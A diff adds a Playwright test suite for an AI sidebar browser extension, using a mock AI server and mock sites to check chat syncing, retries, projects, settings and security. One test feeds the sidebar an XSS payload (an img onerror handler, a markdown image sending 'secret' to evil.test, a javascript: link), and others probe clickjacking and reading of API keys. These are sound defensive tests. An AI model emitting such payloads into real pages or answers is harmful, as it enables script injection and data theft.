@@ -1,0 +1,257 @@
+// Loads the real extension in Chromium against a pretend AI and pretend sites.
+import { test, before, after } from 'node:test';
+import assert from 'node:assert/strict';
+import http from 'node:http';
+import { readFile } from 'node:fs/promises';
+import { fileURLToPath } from 'node:url';
+import { chromium } from 'playwright';
+
+const DIR = fileURLToPath(new URL('..', import.meta.url));
+const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+async function until(fn, what, ms = 8_000) {
+  for (const end = Date.now() + ms; Date.now() < end; await wait(40)) { const v = await fn(); if (v) return v; }
+  assert.fail(`Timed out waiting for: ${what}`);
+}
+const serve = (handler) => new Promise((done) => {
+  const s = http.createServer(handler).listen(0, '127.0.0.1', () => done({ url: `http://127.0.0.1:${s.address().port}`, stop: () => { s.closeAllConnections(); s.close(); } }));
+});
+
+let ai, site, ctx, sw, id;
+const asked = []; // what the pretend AI received
+let release; // lets a held answer finish
+
+before(async () => {
+  ai = await serve((q, s) => {
+    let b = '';
+    q.on('data', (d) => (b += d)).on('end', async () => {
+      const m = JSON.parse(b).messages;
+      asked.push(m);
+      const text = m.at(-1).content;
+      const put = (t) => s.write(`${JSON.stringify({ message: { content: t } })}\n`);
+      if (text.includes('FAIL')) { s.statusCode = 400; return s.end('{"error":"broken on purpose"}'); }
+      if (text.includes('EVIL')) put('<img src=x onerror="document.title=\'hacked\'"> ![x](https://evil.test/?q=secret) [ok](javascript:alert(1)) [site](https://good.test)');
+      else if (text.includes('HOLD')) { put('First half, '); await new Promise((r) => { release = r; q.socket.on('close', r); }); put('second half.'); }
+      else if (text.includes('<text>')) put('We are asking residents.');
+      else put(`Echo: ${text.split('\n').at(-1)}`);
+      s.end('{"done":true}\n');
+    });
+  });
+  site = await serve((q, s) => {
+    s.setHeader('content-type', 'text/html');
+    if (q.url.startsWith('/attack')) return s.end(`<body>free prizes<iframe id=f width=400 height=600 src="chrome-extension://${id}/src/sidebar/sidebar.html"></iframe>`);
+    if (q.url.startsWith('/embeds-exam')) return s.end('<body>Course page<iframe src="/mod/quiz/attempt.php"></iframe>');
+    if (q.url.includes('/mod/quiz')) return s.end('<body>Question 1');
+    s.end(`<title>River ${q.url}</title><body style="margin:40px"><p id=p>The gauge read 4.2 metres on Tuesday.</p><textarea id=t rows=3 cols=40>We is asking residents.</textarea>`);
+  });
+  ctx = await chromium.launchPersistentContext('', { channel: 'chromium', headless: true, viewport: { width: 1200, height: 800 }, args: [`--disable-extensions-except=${DIR}`, `--load-extension=${DIR}`] });
+  sw = ctx.serviceWorkers()[0] || (await ctx.waitForEvent('serviceworker'));
+  id = new URL(sw.url()).host;
+  // The shape that v0.2 stored, to prove that existing data still works.
+  await sw.evaluate(async (endpoint) => chrome.storage.local.set({
+    'extent.settings': { theme: 'light', activeProvider: 'ollama', fallbackOrder: ['ollama'], providers: { ollama: { enabled: true, endpoint }, openai: { enabled: false, apiKey: 'sk-secret' } } },
+    'extent.projects': [{ id: 'p_old', name: 'Old project', goal: 'Old goal', notes: '', archived: false, createdAt: 1, updatedAt: 1 }],
+    'extent.activeProjectId': 'p_old',
+    'extent.convo.p_old': [{ role: 'user', content: 'old question', ts: 1 }, { role: 'assistant', content: 'old answer', ts: 2 }],
+  }), ai.url);
+});
+after(async () => { release?.(); await ctx?.close(); ai?.stop(); site?.stop(); });
+
+const stored = (key) => sw.evaluate(async (k) => (await chrome.storage.local.get(k))[k], key);
+const sidebar = (p) => p.frames().find((f) => f.url().includes('sidebar.html'));
+async function visit(path) { const p = await ctx.newPage(); await p.goto(site.url + path); await p.bringToFront(); return p; }
+async function toggle(p) {
+  await p.bringToFront();
+  await sw.evaluate(async (url) => { const [t] = await chrome.tabs.query({ url: `${url}*` }); await chrome.tabs.sendMessage(t.id, { type: 'TOGGLE_SIDEBAR' }); }, p.url());
+}
+async function open(path) {
+  const p = await visit(path);
+  await toggle(p);
+  const f = await until(() => sidebar(p), 'the sidebar');
+  await f.waitForSelector('#input', { state: 'visible' });
+  return { p, f };
+}
+const ask = async (f, text) => { await f.fill('#input', text); await f.press('#input', 'Enter'); };
+const answered = (f, text) => f.waitForSelector(`.answer:not(.live):has-text("${text}")`);
+
+test('data from v0.2 is still there', async () => {
+  const { p, f } = await open('/upgrade');
+  await answered(f, 'old answer');
+  assert.equal(await f.inputValue('#project'), 'p_old');
+  await p.close();
+});
+test('two tabs in one chat keep every message, and stay in step', async () => {
+  const a = await open('/a'), b = await open('/b');
+  await ask(a.f, 'from A'); await answered(a.f, 'Echo: from A');
+  await ask(b.f, 'from B'); await answered(b.f, 'Echo: from B');
+  assert.deepEqual((await stored('extent.convo.p_old')).map((m) => m.content), ['old question', 'old answer', 'from A', 'Echo: from A', 'from B', 'Echo: from B']);
+  await answered(a.f, 'Echo: from B');
+  await a.p.close(); await b.p.close();
+});
+test('Page sends the page with the question, and the answer says so', async () => {
+  const { p, f } = await open('/basis');
+  await ask(f, 'no page'); await answered(f, 'Echo: no page');
+  assert.ok(!asked.at(-1).at(-1).content.includes('4.2 metres'));
+  await f.click('#attachPage');
+  await ask(f, 'use page'); await answered(f, 'Echo: use page');
+  assert.ok(asked.at(-1).at(-1).content.includes('4.2 metres'));
+  assert.match(await f.locator('.answer').last().locator('.basis').textContent(), /River \/basis/);
+  await p.close();
+});
+test('Screen sends a picture', async () => {
+  const { p, f } = await open('/screen');
+  await f.click('#attachScreen');
+  await ask(f, 'look'); await answered(f, 'Echo: look');
+  assert.ok(asked.at(-1).at(-1).images[0].length > 1_000);
+  await p.close();
+});
+test('an answer survives moving to another page, and the sidebar stays open', async () => {
+  const { p, f } = await open('/first');
+  await ask(f, 'HOLD on');
+  await f.waitForSelector('.answer.live:has-text("First half")');
+  await p.goto(`${site.url}/second`);
+  const g = await until(() => sidebar(p), 'the sidebar to reopen');
+  await g.waitForSelector('.answer.live:has-text("First half")');
+  release();
+  await answered(g, 'First half, second half.');
+  await g.click('#closeBtn');
+  await p.goto(`${site.url}/third`); await wait(500);
+  assert.equal(sidebar(p), undefined);
+  await p.close();
+});
+test('Stop keeps what has arrived', async () => {
+  const { p, f } = await open('/stop');
+  await ask(f, 'HOLD again');
+  await f.waitForSelector('.answer.live:has-text("First half")');
+  await f.click('#sendBtn');
+  await f.waitForSelector('.basis:has-text("You stopped it here")');
+  assert.equal(await f.textContent('#sendBtn'), 'Ask');
+  await p.close();
+});
+test('if Chrome stops the worker mid-answer, the sidebar says so and can try again', async () => {
+  const { p, f } = await open('/killed');
+  await ask(f, 'HOLD this');
+  await f.waitForSelector('.answer.live:has-text("First half")');
+  const o = await ctx.newPage();
+  await o.goto(`chrome-extension://${id}/src/options/options.html`);
+  const own = await ctx.newCDPSession(o);
+  await own.send('ServiceWorker.enable');
+  await sw.evaluate(() => { globalThis.sameWorker = true; });
+  await own.send('ServiceWorker.stopAllWorkers');
+  await o.close(); await p.bringToFront();
+  await f.waitForSelector('.trouble:has-text("interrupted")');
+  sw = ctx.serviceWorkers().at(-1);
+  assert.equal(await sw.evaluate(() => globalThis.sameWorker), undefined, 'the worker really was replaced');
+  const held = asked.length;
+  await f.click('.trouble button:has-text("Try again")');
+  await until(() => asked.length > held, 'the second try');
+  await f.waitForSelector('.answer.live:has-text("First half")');
+  release();
+  await answered(f, 'First half, second half.');
+  await p.close();
+});
+test('a failure can be tried again without repeating the question', async () => {
+  const { p, f } = await open('/fail');
+  const n = (await stored('extent.convo.p_old')).length;
+  await ask(f, 'FAIL please');
+  await f.waitForSelector('.trouble:has-text("broken on purpose")');
+  await f.click('.trouble button:has-text("Try again")');
+  await until(async () => asked.filter((m) => m.at(-1).content.endsWith('FAIL please')).length === 2, 'the second try');
+  await f.waitForSelector('.trouble');
+  assert.equal((await stored('extent.convo.p_old')).length, n + 2);
+  await p.close();
+});
+test('an answer cannot inject code, load images or make unsafe links', async () => {
+  const { p, f } = await open('/evil');
+  const loads = []; ctx.on('request', (r) => r.url().includes('evil.test') && loads.push(r.url()));
+  await ask(f, 'EVIL'); await answered(f, 'onerror');
+  const last = f.locator('.answer').last();
+  assert.equal(await last.locator('img').count(), 0);
+  assert.deepEqual(await last.locator('a').evaluateAll((as) => as.map((a) => a.protocol)), ['https:', 'https:']);
+  assert.deepEqual(loads, []);
+  await p.close();
+});
+test('saving an answer adds it to the project, and later questions use it', async () => {
+  const { p, f } = await open('/save');
+  await f.click('#menuBtn'); await f.click('#newProject');
+  await f.fill('#pfName', 'Flood'); await f.fill('#pfGoal', 'Brief the council'); await f.click('#projectForm .main');
+  await f.waitForSelector('.start:has-text("Brief the council")');
+  await f.click('#attachPage');
+  await ask(f, 'remember this'); await answered(f, 'Echo: remember this');
+  await f.click('.acts button:has-text("Save")');
+  await f.waitForSelector('.acts button:has-text("Saved to project")');
+  await f.click('#attachPage');
+  await ask(f, 'next'); await answered(f, 'Echo: next');
+  const [sys, ...rest] = asked.at(-1);
+  assert.ok(sys.content.includes('Brief the council') && rest.at(-1).content.includes('- Echo: remember this'));
+  await p.close();
+});
+test('a website that frames the sidebar gets a blank page', async () => {
+  const p = await visit('/attack'); await wait(700);
+  const f = sidebar(p);
+  assert.ok(f, 'the frame loaded');
+  assert.equal(await f.locator('body').isVisible(), false);
+  assert.equal(await f.locator('#project option').count(), 0);
+  await p.close();
+});
+test('exam pages are refused, including an exam inside a frame', async () => {
+  for (const path of ['/mod/quiz/attempt.php', '/embeds-exam']) {
+    const p = await visit(path); await toggle(p); await wait(500);
+    assert.equal(sidebar(p), undefined, path);
+    await p.close();
+  }
+});
+test('page scripts and content scripts cannot read keys, and the sidebar never gets them', async () => {
+  const { p, f } = await open('/keys');
+  const seen = await sw.evaluate(async (url) => {
+    const [t] = await chrome.tabs.query({ url: `${url}*` });
+    const [r] = await chrome.scripting.executeScript({ target: { tabId: t.id }, func: async () => {
+      const direct = await chrome.storage.local.get(null).then(JSON.stringify, (e) => `refused: ${e.message}`);
+      return [direct, JSON.stringify(await chrome.runtime.sendMessage({ type: 'GET_SETTINGS_PUBLIC' }))];
+    } });
+    return r.result;
+  }, p.url());
+  assert.match(seen[0], /refused/); assert.match(seen[1], /Unknown message/);
+  assert.ok(!JSON.stringify(await f.evaluate(() => chrome.runtime.sendMessage({ type: 'GET_SETTINGS_PUBLIC' }))).includes('sk-secret'));
+  await p.close();
+});
+test('Fix replaces the selected text on the page', async () => {
+  const p = await visit('/write'); await wait(300);
+  await p.locator('#t').selectText(); await p.keyboard.press('Shift'); await wait(200);
+  const box = await p.locator('#t').boundingBox();
+  await p.mouse.click(box.x + 232, box.y + box.height + 28); // Fix, in the closed toolbar
+  await until(() => asked.at(-1).at(-1).content.includes('Correct spelling'), 'the Fix request');
+  await wait(300);
+  const y = box.y + box.height + 8;
+  for (let dy = 60; dy < 220 && (await p.inputValue('#t')) !== 'We are asking residents.'; dy += 12) await p.mouse.click(box.x + 310, y + dy);
+  assert.equal(await p.inputValue('#t'), 'We are asking residents.');
+  await p.close();
+});
+test('the sidebar can be resized, and remembers', async () => {
+  const { p, f } = await open('/size');
+  const width = () => f.evaluate(() => innerWidth);
+  const before = await width();
+  await p.mouse.move(1200 - before - 2, 300); await p.mouse.down(); await p.mouse.move(650, 300, { steps: 4 }); await p.mouse.up();
+  await until(async () => Math.abs((await width()) - 550) < 4, 'the new width');
+  await until(async () => (await stored('extent.sidebarWidth')) === 550, 'the width to be saved');
+  await p.close();
+});
+test('settings save themselves, and a backup restores without keys', async () => {
+  const o = await ctx.newPage();
+  await o.goto(`chrome-extension://${id}/src/options/options.html`);
+  await o.selectOption('#theme', 'dark');
+  await until(async () => (await stored('extent.settings')).theme === 'dark', 'the theme to be saved');
+  const [file] = await Promise.all([o.waitForEvent('download'), o.click('#export')]);
+  const path = await file.path();
+  const backup = await readFile(path, 'utf8');
+  assert.ok(!backup.includes('sk-secret'));
+  const chat = (await stored('extent.convo.p_old')).filter((m) => m.role !== 'error');
+  await sw.evaluate(() => chrome.storage.local.remove(['extent.projects', 'extent.convo.p_old']));
+  await o.setInputFiles('#import', { name: 'b.json', mimeType: 'application/json', buffer: Buffer.from(backup) });
+  await o.waitForSelector('#dataNote:has-text("Restored 2 projects")');
+  assert.deepEqual((await stored('extent.projects')).map((p) => p.name), ['Old project', 'Flood']);
+  assert.equal((await stored('extent.convo.p_old')).length, chat.length);
+  assert.equal((await stored('extent.settings')).providers.openai.apiKey, 'sk-secret');
+  await o.setInputFiles('#import', { name: 'c.json', mimeType: 'application/json', buffer: Buffer.from('{"a":1}') });
+  await o.waitForSelector('#dataNote.bad');
+  await o.close();
+});
